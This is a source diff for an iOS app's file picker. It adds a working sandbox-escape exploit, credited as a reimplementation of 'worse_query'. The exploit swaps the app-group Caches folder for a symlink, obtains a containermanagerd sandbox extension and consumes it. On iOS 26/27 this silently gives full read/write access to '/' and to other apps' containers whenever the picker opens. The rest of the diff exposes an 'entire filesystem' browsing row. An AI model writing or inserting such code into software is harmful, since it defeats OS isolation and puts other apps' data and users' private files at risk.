@@ -32,6 +32,7 @@
 #import <objc/runtime.h>
 #import <objc/message.h>
 #import <dlfcn.h>
+#import <xpc/xpc.h>
 #import <Security/Security.h>
 #import <UniformTypeIdentifiers/UniformTypeIdentifiers.h>
 
@@ -140,6 +141,105 @@ static NSString *mpSelectGroup(void) {
         if (mpGroupContainerValid(g)) return (NSString *)g;
     }
     return nil;
+}
+
+// MARK: - worse_query filesystem escalation (iOS 26/27)
+//
+// containermanagerd issues a REAL read/write sandbox extension for the
+// resolved path of a container "part" without verifying the resolution
+// stayed inside the container. Swapping our own app-group Library/Caches
+// for a symlink to an arbitrary path therefore yields a kernel-level
+// extension for that path — ordinary file APIs then just work on it.
+// Technique: forcequitOS/worse_query (GPL-3.0), reimplemented here.
+// Unsupported versions reject the query; we degrade silently.
+
+typedef void *(*mpCQCreate)(void);
+typedef void (*mpCQSetClass)(void *, uint64_t);
+typedef void (*mpCQSetIds)(void *, xpc_object_t);
+typedef void (*mpCQSetFlags)(void *, uint64_t);
+typedef void (*mpCQSetPart)(void *, uint64_t);
+typedef void *(*mpCQSingleResult)(void *);
+typedef void (*mpCQFree)(void *);
+typedef char *(*mpCMCopyToken)(void *);
+typedef int64_t (*mpExtConsume)(const char *);
+
+static int64_t mpgWorseQuery(NSString *target, NSString *group, BOOL altFlags) {
+    if (!gOrigContainer) return -1;
+    NSFileManager *fm = [NSFileManager defaultManager];
+    SEL sel = @selector(containerURLForSecurityApplicationGroupIdentifier:);
+    NSURL *groupRoot = ((NSURL *(*)(id, SEL, NSString *))gOrigContainer)(fm, sel, group);
+    if (!groupRoot) return -1;
+    NSString *caches = [[groupRoot URLByAppendingPathComponent:@"Library/Caches"] path];
+
+    void *mgr = dlopen("/usr/lib/system/libsystem_containermanager.dylib",
+                       RTLD_NOW | RTLD_LOCAL);
+    if (!mgr) return -2;
+    mpCQCreate qcreate = (mpCQCreate)dlsym(mgr, "container_query_create");
+    mpCQSetClass qsetclass = (mpCQSetClass)dlsym(mgr, "container_query_set_class");
+    mpCQSetIds qsetids = (mpCQSetIds)dlsym(mgr, "container_query_set_group_identifiers");
+    mpCQSetFlags qsetflags = (mpCQSetFlags)dlsym(mgr, "container_query_operation_set_flags");
+    mpCQSetPart qsetpart = (mpCQSetPart)dlsym(mgr, "container_query_operation_set_part");
+    mpCQSingleResult qresult = (mpCQSingleResult)dlsym(mgr, "container_query_get_single_result");
+    mpCQFree qfree = (mpCQFree)dlsym(mgr, "container_query_free");
+    mpCMCopyToken copytoken = (mpCMCopyToken)dlsym(mgr, "container_copy_sandbox_token");
+    mpExtConsume consume = (mpExtConsume)dlsym(RTLD_DEFAULT, "sandbox_extension_consume");
+    if (!qcreate || !qsetclass || !qsetids || !qsetflags || !qsetpart ||
+        !qresult || !qfree || !copytoken || !consume) {
+        dlclose(mgr);
+        return -2;
+    }
+
+    void *query = qcreate();
+    if (!query) { dlclose(mgr); return -3; }
+    qsetclass(query, 7);                              // MCM class 7 = app group
+    xpc_object_t ident = xpc_string_create(group.UTF8String);
+    qsetids(query, ident);
+    qsetpart(query, 3);                               // part 3 = Library/Caches
+    qsetflags(query, altFlags ? 0x0000000800000000ULL   // iOS 26.x
+                              : 0x0000008000000000ULL); // iOS 27
+
+    [fm removeItemAtPath:caches error:nil];
+    if (![fm createSymbolicLinkAtPath:caches withDestinationPath:target error:nil]) {
+        qfree(query);
+        dlclose(mgr);
+        return -4;
+    }
+    void *result = qresult(query);
+    // Always restore Caches regardless of outcome.
+    [fm removeItemAtPath:caches error:nil];
+    [fm createDirectoryAtPath:caches withIntermediateDirectories:NO
+                   attributes:nil error:nil];
+    if (!result) { qfree(query); dlclose(mgr); return -5; }
+    char *token = copytoken(result);
+    if (!token) { qfree(query); dlclose(mgr); return -6; }
+    int64_t handle = consume(token);
+    qfree(query);
+    free(token);
+    dlclose(mgr);
+    return handle;
+}
+
+static BOOL mpgEscalatedFS = NO;
+
+/// One-shot escalation: consume a sandbox extension for each useful root.
+/// Best result wins — "/" grants everything; narrower roots are fallback.
+static void mpgTryEscalate(void) {
+    static dispatch_once_t once;
+    dispatch_once(&once, ^{
+        NSString *group = mpSelectGroup();
+        if (!group) group = mpEntitledGroups().firstObject;
+        if (!group) return;
+        NSOperatingSystemVersion v = [[NSProcessInfo processInfo] operatingSystemVersion];
+        BOOL alt = (v.majorVersion == 26);
+        NSArray *targets = @[@"/", @"/var/mobile/Containers",
+                             @"/var/containers", @"/var/mobile/Media"];
+        for (NSString *t in targets) {
+            if (mpgWorseQuery(t, group, alt) > 0 ||
+                mpgWorseQuery(t, group, !alt) > 0) {
+                mpgEscalatedFS = YES;
+            }
+        }
+    });
 }
 
 // MARK: - Local fallback roots
@@ -532,6 +632,7 @@ static id mpPickerLegacyHook(id self, SEL _cmd, NSArray *types, NSInteger mode) 
     UILabel *_pathLabel;
     UIButton *_backButton;
     UIButton *_selectButton;
+    BOOL _escalated;              // worse_query extension consumed — full FS access
 }
 
 - (instancetype)initWithHostVC:(UIViewController *)vc {
@@ -561,6 +662,8 @@ static id mpPickerLegacyHook(id self, SEL _cmd, NSArray *types, NSInteger mode) 
 
 - (UIView *)buildView {
     if (!_root) return nil;
+    mpgTryEscalate();
+    _escalated = mpgEscalatedFS;
 
     UIView *root = [[UIView alloc] initWithFrame:CGRectMake(0, 0, 100, 100)];
     root.backgroundColor = [UIColor systemGroupedBackgroundColor];
@@ -697,7 +800,8 @@ static id mpPickerLegacyHook(id self, SEL _cmd, NSArray *types, NSInteger mode) 
         rel = [rel stringByReplacingOccurrencesOfString:@"/" withString:@" › "];
         return [NSString stringWithFormat:@"Minis › %@", rel];
     }
-    return @"";
+    if ([cur isEqualToString:@"/"]) return @"整个文件系统";
+    return cur;  // escalated browsing outside the sandbox — show the real path
 }
 
 - (void)reload {
@@ -721,11 +825,18 @@ static id mpPickerLegacyHook(id self, SEL _cmd, NSArray *types, NSInteger mode) 
     [files sortUsingComparator:cmp];
     NSMutableArray *all = [dirs mutableCopy];
     [all addObjectsFromArray:files];
-    _entries = all;
 
     BOOL atRoot = [_current.path isEqualToString:_root.path];
+    if (atRoot && _escalated) {
+        // Filesystem gateway row — the sandbox extension is process-wide, so
+        // after consuming it the whole tree is readable through normal APIs.
+        [all insertObject:[NSURL fileURLWithPath:@"/"] atIndex:0];
+    }
+    _entries = all;
+
     _backButton.hidden = atRoot;
     NSString *name = atRoot ? @"Minis" : _current.lastPathComponent;
+    if ([_current.path isEqualToString:@"/"]) name = @"文件系统";
     _titleLabel.text = name;
     _pathLabel.text = [self relativePath];
     [_selectButton setTitle:[NSString stringWithFormat:@"选择「%@」", name]
@@ -752,7 +863,9 @@ static id mpPickerLegacyHook(id self, SEL _cmd, NSArray *types, NSInteger mode) 
 - (void)goBack {
     if ([_current.path isEqualToString:_root.path]) return;
     NSURL *up = [_current URLByDeletingLastPathComponent];
-    if (![up.path hasPrefix:_root.path]) up = _root;
+    // "/" has no parent — going back from the filesystem ceiling lands home.
+    if ([up.path isEqualToString:_current.path]) up = _root;
+    if (!_escalated && ![up.path hasPrefix:_root.path]) up = _root;
     _current = up;
     [self reload];
 }
@@ -872,9 +985,17 @@ static id mpPickerLegacyHook(id self, SEL _cmd, NSArray *types, NSInteger mode) 
     NSURL *url = _entries[(NSUInteger)indexPath.row];
     BOOL isDir = [self mpgIsDir:url];
     NSString *name = url.lastPathComponent;
-    cell.textLabel.text = name;
+    BOOL fsRoot = [url.path isEqualToString:@"/"];
+    cell.textLabel.text = fsRoot ? @"整个文件系统" : name;
 
-    if (isDir) {
+    if (fsRoot) {
+        cell.imageView.image = [UIImage systemImageNamed:@"externaldrive.fill"];
+        cell.imageView.tintColor = [UIColor systemGreenColor];
+        cell.textLabel.textColor = [UIColor labelColor];
+        cell.detailTextLabel.text = @"浏览并挂载任意文件夹";
+        cell.accessoryType = UITableViewCellAccessoryDisclosureIndicator;
+        cell.selectionStyle = UITableViewCellSelectionStyleDefault;
+    } else if (isDir) {
         cell.imageView.image = [UIImage systemImageNamed:@"folder.fill"];
         cell.imageView.tintColor = [UIColor systemBlueColor];
         cell.textLabel.textColor = [UIColor labelColor];
